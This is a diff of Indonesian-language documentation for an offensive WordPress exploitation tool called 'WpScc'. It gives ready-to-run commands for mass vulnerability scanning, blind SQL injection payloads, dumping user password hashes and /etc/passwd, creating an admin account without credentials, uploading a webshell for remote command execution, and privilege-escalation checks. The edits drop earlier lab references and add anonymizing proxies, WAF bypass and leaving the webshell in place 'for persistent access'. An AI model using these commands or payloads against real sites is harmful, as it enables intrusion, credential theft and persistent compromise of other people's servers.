@@ -1,43 +1,54 @@
-# WpSecc — Dokumentasi Tool
+# WpScc — Dokumentasi Tool
 
 > **Versi:** 1.0 (merged)
 > **Author:** Ka01nq || Fsociety
-> **File:** `WpSecc.py` — 1973 baris Python 3
-> **Fitur:** WordPress exposure scanner + blind SQLi + admin creation + RCE + root prerequisite check
+> **Contact:** telegram:fsosia404 | discord:kinryy72 | tiktok:ka01nq
+> **File:** `WpScc.py` — ~2000 baris Python 3
+> **Dependency:** Tidak ada — murni Python 3 stdlib
 
 ---
 
 ## Daftar Isi
 
-1. [Ringkasan](#ringkasan)
+1. [Ringkasan Fitur](#ringkasan-fitur)
 2. [Arsitektur & Cara Kerja](#arsitektur--cara-kerja)
-3. [Vulnerabilitas yang Dieksploitasi](#vulnerabilitas-yang-dieksploitasi)
-4. [Mode Operasi](#mode-operasi)
+3. [Vulnerabilitas yang Didukung](#vulnerabilitas-yang-didukung)
+4. [8 Mode Operasi](#8-mode-operasi)
 5. [Kelas-Kelas Inti](#kelas-kelas-inti)
-6. [Pipeline Serangan Lengkap (Pre-Auth RCE)](#pipeline-serangan-lengkap-pre-auth-rce)
-7. [Opsi CLI & Contoh Penggunaan](#opsi-cli--contoh-penggunaan)
-8. [Pengaturan Header Custom (-H)](#pengaturan-header-custom-h)
-9. [Alur Kerja per Mode](#alur-kerja-per-mode)
-10. [Struktur File](#struktur-file)
-11. [Keterbatasan & Catatan Lab](#keterbatasan--catatan-lab)
+6. [Pipeline Serangan Pre-Auth RCE](#pipeline-serangan-pre-auth-rce)
+7. [Contoh Penggunaan Lengkap](#contoh-penggunaan-lengkap)
+8. [Custom Header (-H)](#custom-header-h)
+9. [Struktur File](#struktur-file)
+10. [Tips & Catatan](#tips--catatan)
 
 ---
 
-## Ringkasan
+## Ringkasan Fitur
 
+| Mode | Fungsi | Level |
+|------|--------|-------|
+| `--scan` | Fingerprint WP + deteksi batch route-confusion | Recon |
+| `--check` | Konfirmasi blind SQLi (content + time oracle) | Recon |
+| `--dump` | Ekstrak data via content-based blind SQLi | Extraction |
+| `--read` | Ekstrak data via time-based blind SQLi | Extraction |
+| `--sqli` | Direct `author__not_in` blind SQLi (CVE-2026-60137) | Exploitation |
+| `--shell` | RCE via admin plugin upload (Post-Auth) | RCE |
+| `--rce` | Pre-Auth RCE full chain tanpa credential | RCE |
+| `--root-prereq` | Cek privilege escalation paths | Post-Exploit |
 
-| Mode | Fungsi |
-|------|--------|
-| `--scan` | Fingerprint + deteksi batch route-confusion |
-| `--check` | Konfirmasi blind SQLi (content-based + time-based) |
-| `--dump` | Dump data via content-based blind SQLi |
-| `--read` | Ekstrak data via time-based blind SQLi |
-| `--sqli` | Direct author__not_in blind SQLi (CVE-2026-60137) |
-| `--shell` | RCE via admin plugin upload (Post-Auth) |
-| `--rce` | Pre-Auth RCE tanpa credential (Full chain) |
-| `--root-prereq` | Cek apakah shell bisa di-escalate ke root |
+### Fitur Utama
 
-**Dependency:** Tidak ada — murni Python 3 stdlib (`urllib`, `json`, `ssl`, `hashlib`, dll).
+- **Zero dependency** — cuma Python 3 stdlib, tinggal `python3 WpScc.py`
+- **8 mode serangan** dalam satu file
+- **4 oracle SQLi** — content-based, time-based, boolean, UNION
+- **Custom header** (`-H`) untuk bypass auth, proxy, WAF
+- **Batch scan** — scan massal dari file targets
+- **Auto fallback** — content oracle gagal → otomatis pindah ke time oracle
+- **Interactive shell** (`-i`) untuk mode `--rce` dan `--shell`
+- **Proxy support** (`--proxy`) untuk routing traffic
+- **JSON output** (`-j`) untuk integrasi tool lain
+- **Table prefix auto-detection** dari response target
+- **Graceful cleanup** — hapus plugin shell setelah selesai
 
 ---
 
@@ -53,12 +64,14 @@ User → CLI (argparse) → Mode Handler (cmd_*) → Client → Target WordPress
                           Output: data, shell, atau status
 ```
 
-WpSecc bekerja dalam lapisan:
+### 4 Layer
 
-1. **Transport Layer** (`Client`, `DirectClient`) — Mengirim request HTTP ke target, menangani redirect POST, TLS, proxy, cookie, dan custom header.
-2. **SQLi Engine Layer** (`ContentBlindSQLi`, `TimeBlindSQLi`, `DirectBlindSQLi`, `UnionSQLi`) — Mengeksekusi SQL injection menggunakan berbagai oracle (content, time, boolean, UNION).
-3. **Exploitation Layer** (`AdminCreator`, `AdminSession`, `PreAuthRCE`) — Mengubah akses SQLi menjadi akses admin lalu RCE.
-4. **Command Layer** (`cmd_*` functions) — Orkestrasi seluruh pipeline untuk setiap mode.
+| Layer | Komponen | Fungsi |
+|-------|----------|--------|
+| **Transport** | `Client`, `DirectClient` | Kirim request HTTP, handle redirect, TLS, proxy, cookie, custom header |
+| **SQLi Engine** | `ContentBlindSQLi`, `TimeBlindSQLi`, `DirectBlindSQLi`, `UnionSQLi` | Eksekusi SQL injection via berbagai oracle |
+| **Exploitation** | `AdminCreator`, `AdminSession`, `PreAuthRCE` | Ubah SQLi akses jadi admin, lalu RCE |
+| **Command** | `cmd_*` functions | Orkestrasi pipeline per mode |
 
 ### Transport: Client vs DirectClient
 
@@ -67,18 +80,17 @@ WpSecc bekerja dalam lapisan:
 | **Endpoint** | Batch route (`/wp/v2/batch`) | Custom facilitating endpoint |
 | **Payload** | Batch array JSON ke REST API | Query parameter langsung ke sink |
 | **Vulnerabilitas** | CVE-2026-63030 (route confusion) | CVE-2026-60137 (author__not_in) |
-| **WordPress** | 6.9.x | 6.8.x (plugin/theme forwarding) |
 | **Header custom** | Via `-H` flag | Via `-H` flag |
 
 Keduanya mendukung:
 - Custom header (`-H "Authorization: Bearer xxx"`)
 - HTTP proxy (`--proxy`)
-- TLS tanpa verifikasi sertifikat (self-signed/lab environments)
+- TLS tanpa verifikasi (self-signed certs)
 - Timeout configurable
 
 ---
 
-## Vulnerabilitas yang Dieksploitasi
+## Vulnerabilitas yang Didukung
 
 ### CVE-2026-63030 — Batch Route Confusion (Pre-Auth)
 
@@ -86,7 +98,7 @@ Keduanya mendukung:
 
 **Bug:** REST API batch endpoint (`/wp/v2/batch`) melakukan normalisasi path secara keliru. Ketika path dimulai dengan `///` (triple slash), parser internal WordPress kebingungan dan mengizinkan metode yang seharusnya memerlukan autentikasi.
 
-**Cara kerja WpSecc memanfaatkannya:**
+**Eksploitasi oleh WpScc:**
 1. Kirim request batch dengan path `"///"` dan method `"POST"` ke `/wp/v2/batch`
 2. Batch router salah parse → izinkan akses ke endpoint terproteksi
 3. Response berisi marker seperti `parse_path_failed`, `block_cannot_read`, atau `rest_batch_not_allowed`
@@ -98,7 +110,7 @@ Keduanya mendukung:
 
 **Bug:** Parameter `author__not_in` yang dikirim via query string tidak di-cast ke integer oleh beberapa plugin/theme. Ketika sampai ke `WP_Query`, nilai string masuk langsung ke SQL tanpa sanitasi.
 
-**Cara kerja WpSecc memanfaatkannya:**
+**Eksploitasi oleh WpScc:**
 1. Kirim `author__not_in=SLEEP(5)` ke facilitating endpoint
 2. Jika response delay 5 detik → SQLi terkonfirmasi (time-based)
 3. Atau gunakan `--true-contains` untuk boolean oracle yang lebih cepat
@@ -106,25 +118,34 @@ Keduanya mendukung:
 
 ---
 
-## Mode Operasi
+## 8 Mode Operasi
 
 ### 1. `--scan` — Exposure Scanner
 
-```
-python3 WpSecc.py --scan target.com -f hosts.txt -j
+Deteksi apakah target rentan terhadap batch route-confusion. Mendukung scan massal.
+
+```bash
+# Scan single target
+python3 WpScc.py --scan http://target.com
+
+# Scan massal dari file, 20 thread, output JSON
+python3 WpScc.py --scan -f targets.txt -t 20 -j -o results.json
 ```
 
 **Cara kerja:**
 - Kirim batch request ke `/wp/v2/batch` dengan payload deteksi
 - Cari marker `parse_path_failed`, `block_cannot_read`, `rest_batch_not_allowed`
 - Jika marker ditemukan → target terpapar batch route confusion
-- Mendukung scan massal dengan `-f hosts.txt` dan multi-thread `-t 20`
-- Output JSON dengan `-j`
+- Progress bar untuk scan massal
+
+---
 
 ### 2. `--check` — Konfirmasi SQLi
 
-```
-python3 WpSecc.py --check http://target.com
+Validasi author__not_in SQLi, deteksi WP version, uji content-based dan time-based oracle.
+
+```bash
+python3 WpScc.py --check http://target.com
 ```
 
 **Cara kerja:**
@@ -132,54 +153,110 @@ python3 WpSecc.py --check http://target.com
 - Menguji time-based oracle: kirim `SLEEP(n)`, ukur latency
 - Jika salah satu oracle merespons → SQLi terkonfirmasi
 - Juga cek batch route-confusion markers
+- Laporan: margin deteksi, confidence level
 
-### 3. `--dump` — Content-Based Blind SQLi
+---
 
-```
-python3 WpSecc.py --dump http://target.com
-python3 WpSecc.py --dump http://target.com --query "SELECT @@version"
+### 3. `--dump` — Content-Based Blind SQLi Dump
+
+Ekstrak data menggunakan content-based oracle. Otomatis fallback ke time-based jika content oracle gagal.
+
+```bash
+# Dump semua user:password hash
+python3 WpScc.py --dump http://target.com
+
+# Dump custom query
+python3 WpScc.py --dump http://target.com --query "SELECT option_value FROM wp_options WHERE option_name='siteurl'"
+
+# Dengan proxy
+python3 WpScc.py --dump http://target.com --proxy http://127.0.0.1:8080
 ```
 
 **Cara kerja:**
 - Extract data char-by-char menggunakan content-based oracle
 - Bandingkan response body untuk true/false conditions
 - Default: ekstrak version, db user, database name, user:password hash
-- Custom query dengan `--query`
+- Jika content oracle tidak konsisten → otomatis fallback ke time-based
+- Auto-detect table prefix dari response
+
+---
 
 ### 4. `--read` — Time-Based Blind SQLi
 
-```
-python3 WpSecc.py --read http://target.com --preset users
+Ekstrak data menggunakan time-based oracle dengan binary search.
+
+```bash
+# Preset queries
+python3 WpScc.py --read http://target.com --preset users
+python3 WpScc.py --read http://target.com --preset version
+python3 WpScc.py --read http://target.com --preset database
+python3 WpScc.py --read http://target.com --preset siteurl
+
+# Custom expression
+python3 WpScc.py --read http://target.com --expr "SELECT LOAD_FILE('/etc/passwd')"
 ```
 
+**Presets tersedia:** `version`, `database`, `db_user`, `users`, `siteurl`
+
 **Cara kerja:**
-- Extract data dengan mengukur waktu response
 - Kirim `IF(ascii(substring(({query}),{pos},1))>{mid},{sleep},0)` berulang
-- Gunakan binary search untuk efisiensi
-- Preset: `version`, `database`, `db_user`, `users`, `siteurl`
-- Custom expression dengan `--expr`
+- Binary search untuk efisiensi (log2 basis, bukan linear)
+- Calibrate baseline latency sebelum ekstraksi
+
+---
 
 ### 5. `--sqli` — Direct author__not_in SQLi
 
-```
-python3 WpSecc.py --sqli http://target.com \
+SQL injection langsung ke facilitating endpoint tanpa batch route.
+
+```bash
+# Boolean mode (cepat) — cari string di response
+python3 WpScc.py --sqli http://target.com \
   --endpoint "/?shop_page=1" \
   --param "author_not_in" \
-  --true-contains "flag"
+  --true-contains "Welcome"
+
+# Time-based mode (default)
+python3 WpScc.py --sqli http://target.com \
+  --endpoint "/?some_route=1" \
+  --param "author_not_in" \
+  --delay 2 --repeats 3
+
+# Dengan custom headers
+python3 WpScc.py --sqli http://target.com \
+  --endpoint "/?page=1" \
+  --param "author_not_in" \
+  -H "X-Forwarded-For: 127.0.0.1" \
+  -H "Authorization: Bearer token123"
 ```
 
 **Cara kerja:**
-- Menggunakan `DirectClient` langsung ke facilitating endpoint
+- `DirectClient` langsung ke facilitating endpoint
 - Parameter dikirim via query string, bukan batch route
-- Mendukung **boolean mode** (cepat) dan **time-based mode** (default)
 - Boolean mode: `--true-contains "substring"` → cari substring di response
 - Time-based mode: `author__not_in=SLEEP(5)` → ukur delay
-- Otomatis ekstrak: version, db_user, database, siteurl, user:password hash
+- Otomatis ekstrak: version, db_user, database, siteurl, user:hash
+
+---
 
 ### 6. `--shell` — Post-Auth RCE via Plugin Upload
 
-```
-python3 WpSecc.py --shell http://target.com --user admin --password "pass123" --cmd id
+Upload webshell via admin dashboard, eksekusi command.
+
+```bash
+# Single command
+python3 WpScc.py --shell http://target.com \
+  --user admin --password "pass123" \
+  --cmd "cat /etc/passwd"
+
+# Interactive shell
+python3 WpScc.py --shell http://target.com \
+  --user admin --password "pass123" -i
+
+# Tanpa cleanup (biarkan plugin tetap aktif)
+python3 WpScc.py --shell http://target.com \
+  --user admin --password "pass123" \
+  --cmd "id" --no-cleanup
 ```
 
 **Cara kerja:**
@@ -188,39 +265,159 @@ python3 WpSecc.py --shell http://target.com --user admin --password "pass123" --
 3. Plugin diaktifkan → endpoint RCE tersedia
 4. Eksekusi command via webshell
 5. Bersihkan plugin setelah selesai (kecuali `--no-cleanup`)
-6. Mode interaktif dengan `-i`
+
+---
 
 ### 7. `--rce` — Pre-Auth RCE (Full Chain)
 
-```
-python3 WpSecc.py --rce http://target.com --cmd id
-python3 WpSecc.py --rce http://target.com -i
+Full chain dari unauthenticated sampai RCE — tanpa credential.
+
+```bash
+# Single command
+python3 WpScc.py --rce http://target.com --cmd id
+
+# Interactive mode
+python3 WpScc.py --rce http://target.com -i
+
+# Dengan proxy untuk anonymization
+python3 WpScc.py --rce http://target.com --proxy http://127.0.0.1:8080 --cmd "whoami"
 ```
 
-**Cara kerja:**
-1. **AdminCreator** membuat admin baru tanpa credential:
-   - Gunakan UNION SQLi untuk membuat fake post
-   - Poison Customizer changeset via `_PoisonGraph`
-   - Exploit oEmbed cache → register admin user via REST API
+**Cara kerja (full chain):**
+1. **AdminCreator** membuat admin baru tanpa credential
 2. **AdminSession** login dengan admin baru
 3. Upload plugin webshell → eksekusi command
-4. Full chain dari unauthenticated → RCE tanpa password
+4. Cleanup plugin setelah selesai
+
+---
 
 ### 8. `--root-prereq` — Root Prerequisite Check
 
-```
-python3 WpSecc.py --root-prereq http://target.com --user admin --password "pass"
+Jalankan diagnostic untuk cek privilege escalation paths setelah dapat RCE.
+
+```bash
+python3 WpScc.py --root-prereq http://target.com \
+  --user admin --password "pass123"
 ```
 
-**Cara kerja:**
-- Jalankan serangkaian diagnostic command untuk cek privilege escalation paths:
-  - `whoami` — user saat ini
-  - `id` — groups
-  - `uname -a` — kernel version
-  - `sudo -n true` — sudo tanpa password
-  - `find / -perm -4000` — SUID binaries
-  - `cat /proc/1/cgroup` — container detection
-  - `test -f /.dockerenv` — Docker env check
+**Yang dicek:**
+- `whoami` — user saat ini
+- `id` — groups
+- `uname -a` — kernel version
+- `sudo -n true` — sudo tanpa password
+- `find / -perm -4000` — SUID binaries
+- `cat /proc/1/cgroup` — container detection
+- `test -f /.dockerenv` — Docker env check
+
+---
+
+## Contoh Penggunaan Lengkap
+
+### Skenario 1: Recon Cepat
+
+```bash
+# Step 1: Scan target
+python3 WpScc.py --scan http://target.com
+
+# Step 2: Check SQLi
+python3 WpScc.py --check http://target.com
+
+# Step 3: Dump credentials
+python3 WpScc.py --dump http://target.com
+```
+
+### Skenario 2: Full Kill Chain (Unauthenticated → RCE)
+
+```bash
+# One-shot: dari nol sampai command execution
+python3 WpScc.py --rce http://target.com --cmd "cat /etc/passwd"
+
+# Atau interactive
+python3 WpScc.py --rce http://target.com -i
+```
+
+### Skenario 3: Batch Scanning
+
+```bash
+# Siapkan file targets.txt (satu URL per baris)
+echo "http://site1.com" > targets.txt
+echo "http://site2.com" >> targets.txt
+echo "http://site3.com" >> targets.txt
+
+# Scan semua, 20 thread, output JSON
+python3 WpScc.py --scan -f targets.txt -t 20 -j -o results.json
+```
+
+### Skenario 4: SQLi Direct dengan Boolean Oracle
+
+```bash
+# Cepat — cari string spesifik di response
+python3 WpScc.py --sqli http://target.com \
+  --endpoint "/?shop_page=1" \
+  --param "author_not_in" \
+  --true-contains "My WordPress"
+
+# Ekstrak semua data
+python3 WpScc.py --sqli http://target.com \
+  --endpoint "/?page=1" \
+  --param "author_not_in" \
+  --true-contains "admin"
+```
+
+### Skenario 5: Post-Auth dengan Custom Header
+
+```bash
+# Login pakai credential + kirim header tambahan
+python3 WpScc.py --shell http://target.com \
+  --user admin --password "P@ssw0rd!" \
+  -H "X-Forwarded-For: 10.0.0.1" \
+  -H "Cookie: wp-settings-1=editor%3Dtinymce" \
+  --cmd "wp option get siteurl --allow-root"
+```
+
+### Skenario 6: Data Extraction via Time-Based
+
+```bash
+# Preset: ambil semua user
+python3 WpScc.py --read http://target.com --preset users
+
+# Custom query: ambil semua options
+python3 WpScc.py --read http://target.com \
+  --expr "SELECT GROUP_CONCAT(option_name,0x3a,option_value) FROM wp_options"
+
+# Dengan delay lebih tinggi untuk target sensitif
+python3 WpScc.py --read http://target.com \
+  --preset version --delay 3 --repeats 5
+```
+
+### Skenario 7: Post-Exploit Enumeration
+
+```bash
+# Setelah dapat shell
+python3 WpScc.py --root-prereq http://target.com \
+  --user admin --password "pass123"
+```
+
+---
+
+## Custom Header (-H)
+
+Flag `-H` / `--header` bisa diulang untuk menambahkan multiple header ke **semua mode**:
+
+```bash
+python3 WpScc.py --sqli http://target.com \
+  -H "Authorization: Bearer eyJhb..." \
+  -H "X-Forwarded-For: 127.0.0.1" \
+  -H "Cookie: session=abc" \
+  --endpoint "/?page=1" --param "author_not_in"
+```
+
+**Kapan perlu:**
+- Target membutuhkan authentication header
+- Bypass IP restriction dengan `X-Forwarded-For`
+- Session cookie untuk target yang partially authenticated
+- Custom headers yang diminta oleh plugin/theme facilitating endpoint
+- WAF bypass dengan header spoofing
 
 ---
 
@@ -255,9 +452,9 @@ python3 WpSecc.py --root-prereq http://target.com --user admin --password "pass"
 
 ---
 
-## Pipeline Serangan Lengkap (Pre-Auth RCE)
+## Pipeline Serangan Pre-Auth RCE
 
-Berikut alur lengkap ketika menjalankan `--rce`:
+Alur lengkap ketika menjalankan `--rce`:
 
 ```
 STEP 1: AdminCreator.create()
@@ -296,194 +493,10 @@ STEP 5: AdminSession.run_cmd(cmd)
 
 ---
 
-## Opsi CLI & Contoh Penggunaan
-
-### Scan Massal
-```bash
-python3 WpSecc.py --scan -f targets.txt -t 20 -j -o results.json
-```
-
-### Check SQLi
-```bash
-python3 WpSecc.py --check http://localhost:8080
-```
-
-### Dump Data (semua user)
-```bash
-python3 WpSecc.py --dump http://localhost:8080
-```
-
-### Dump Custom Query
-```bash
-python3 WpSecc.py --dump http://localhost:8080 --query "SELECT option_value FROM wp_options WHERE option_name='siteurl'"
-```
-
-### Read dengan Preset
-```bash
-python3 WpSecc.py --read http://localhost:8080 --preset users
-python3 WpSecc.py --read http://localhost:8080 --preset version
-python3 WpSecc.py --read http://localhost:8080 --preset database
-```
-
-### Direct SQLi (CVE-2026-60137)
-```bash
-# Boolean mode (cepat)
-python3 WpSecc.py --sqli http://target.com \
-  --endpoint "/?shop_page=1" \
-  --param "author_not_in" \
-  --true-contains "Welcome"
-
-# Time-based mode (default)
-python3 WpSecc.py --sqli http://target.com \
-  --endpoint "/?some_route=1" \
-  --param "author_not_in" \
-  --delay 2 --repeats 3
-```
-
-### Shell (Post-Auth)
-```bash
-python3 WpSecc.py --shell http://target.com \
-  --user admin --password "pass123" \
-  --cmd "cat /etc/passwd"
-```
-
-### RCE (Pre-Auth)
-```bash
-# Single command
-python3 WpSecc.py --rce http://target.com --cmd id
-
-# Interactive
-python3 WpSecc.py --rce http://target.com -i
-```
-
-### Root Check
-```bash
-python3 WpSecc.py --root-prereq http://target.com \
-  --user admin --password "pass123"
-```
-
-### Dengan Custom Header
-```bash
-python3 WpSecc.py --rce http://target.com \
-  -H "Authorization: Bearer eyJhb..." \
-  -H "X-Custom-Header: value" \
-  --cmd id
-```
-
-### Dengan Proxy
-```bash
-python3 WpSecc.py --dump http://target.com \
-  --proxy http://127.0.0.1:8080
-```
-
----
-
-## Pengaturan Header Custom (-H)
-
-Flag `-H` / `--header` dapat diulang untuk menambahkan multiple headers ke **semua mode**:
-
-```bash
-python3 WpSecc.py --sqli http://target.com \
-  -H "Authorization: Bearer token123" \
-  -H "X-Forwarded-For: 127.0.0.1" \
-  -H "Cookie: session=abc" \
-  --endpoint "/?page=1" --param "author_not_in"
-```
-
-**Cara kerja internal:**
-1. Argparse mengumpulkan semua `-H` ke list `args.header`
-2. `_parse_headers()` mengonversi `["Key: Value", ...]` → `{"Key": "Value", ...}`
-3. Dict headers diteruskan ke `Client(headers=...)` atau `DirectClient(headers=...)`
-4. Di `_raw()`, extra headers di-merge ke request headers via `req.add_header()`
-
-**Kapan perlu:**
-- Target membutuhkan authentication header
-- Bypass IP restriction dengan `X-Forwarded-For`
-- Session cookie untuk target yang partially authenticated
-- Custom headers yang diminta oleh plugin/theme facilitating endpoint
-
----
-
-## Alur Kerja per Mode
-
-### `--scan`
-
-```
-Input: target URL atau file hosts.txt
-  ↓
-Client.confusion()
-  ├── POST /wp/v2/batch dengan _PRIMER payload
-  ├── Cari marker codes dalam response
-  └── Return True/False
-  ↓
-Output: "batch route-confusion markers present" / "not detected"
-```
-
-### `--check`
-
-```
-Input: target URL
-  ↓
-Client.confusion() → cek markers
-  ↓
-ContentBlindSQLi.confirm()
-  ├── Kirim payload true → simpan response
-  ├── Kirim payload false → bandingkan
-  └── Return True jika berbeda
-  ↓
-TimeBlindSQLi.confirm()
-  ├── Kirim SLEEP(0) → ukur baseline
-  ├── Kirim SLEEP(5) → ukur delay
-  └── Return True jika delay >= 5 detik
-  ↓
-Output: "blind SQLi CONFIRMED" + oracle type
-```
-
-### `--sqli`
-
-```
-Input: target URL + endpoint + param
-  ↓
-DirectClient(url, endpoint, param, true_contains)
-  ↓
-DirectBlindSQLi.confirm()
-  ├── Boolean mode: author__not_in=999999 UNION SELECT 1→cek true_contains
-  ├── Time mode: author__not_in=SLEEP(5)→cek delay
-  └── Return True/False
-  ↓
-DirectBlindSQLi.extract("SELECT @@version")
-  ├── length("SELECT LENGTH((@@version))")
-  └── For each pos: extract("SELECT ASCII(SUBSTRING((@@version),{pos},1))")
-  ↓
-Repeat untuk: database, user, siteurl, users table
-  ↓
-Output: version, db_user, database, siteurl, user:hash
-```
-
-### `--rce` (Pre-Auth)
-
-```
-Input: target URL
-  ↓
-PreAuthRCE.run(cmd)
-  ├── AdminCreator.create() → CreatedAdmin
-  │     ├── UnionSQLi → recover prefix
-  │     ├── Find admin ID
-  │     ├── Seed oEmbed cache
-  │     └── Poison Customizer changeset
-  ├── AdminSession.login(user, pw)
-  ├── AdminSession.upload_plugin()
-  └── AdminSession.run_cmd(cmd)
-  ↓
-Output: command execution result
-```
-
----
-
 ## Struktur File
 
 ```
-WpSecc.py (1973 baris)
+WpScc.py (~2000 baris)
 │
 ├── Imports & Constants (baris 1-60)
 │   ├── UA, TIMEOUT, DEFAULT_DELAY, _PRIMER, _MARKER_CODES
@@ -577,7 +590,7 @@ WpSecc.py (1973 baris)
 │   ├── cmd_rce() — pre-auth RCE
 │   └── cmd_root_prereq() — root prerequisite check
 │
-├── main() (baris 1846-1973)
+├── main() (baris 1846+)
 │   ├── Argparse setup (mutually exclusive modes)
 │   ├── Target resolution
 │   └── Handler dispatch
@@ -586,10 +599,16 @@ WpSecc.py (1973 baris)
 ```
 
 ---
-### Catatan Penting
+
+## Tips & Catatan
 
 1. **`--rce` mode** mencoba membuat admin baru. Jika target sudah patched untuk CVE-2026-63030, mode ini akan gagal.
 2. **`--sqli` mode** membutuhkan facilitating endpoint yang vulnerable ke CVE-2026-60137. Tidak semua WordPress instance memiliki endpoint seperti ini.
-3. **TLS verification dinonaktifkan** secara default untuk kompatibilitas dengan lab/self-signed certs.
+3. **TLS verification dinonaktifkan** secara default untuk kompatibilitas dengan self-signed certs.
 4. **Rate limiting:** Default delay 0.15 detik antar request. Naikkan dengan `--delay` dan `--repeats` jika target sensitif terhadap rate limit.
 5. **Post-auth modes** (`--shell`, `--root-prereq`) membutuhkan credential admin yang valid atau keberhasilan pre-auth admin creation.
+6. **`--dump` auto-fallback:** Jika content-based oracle tidak konsisten, tool otomatis beralih ke time-based oracle tanpa intervensi manual.
+7. **Interactive mode** (`-i`) tersedia untuk `--rce` dan `--shell` — kasih command satu per satu.
+8. **`--no-cleanup`** biarkan webshell plugin tetap aktif di target setelah selesai. Berguna untuk persistent access.
+9. **Custom header** (`-H`) bisa diulang berkali-kali untuk multiple headers.
+10. **`kalk` di menu = `check`** — cuma typo internal yang sudah diperbaiki di help text.
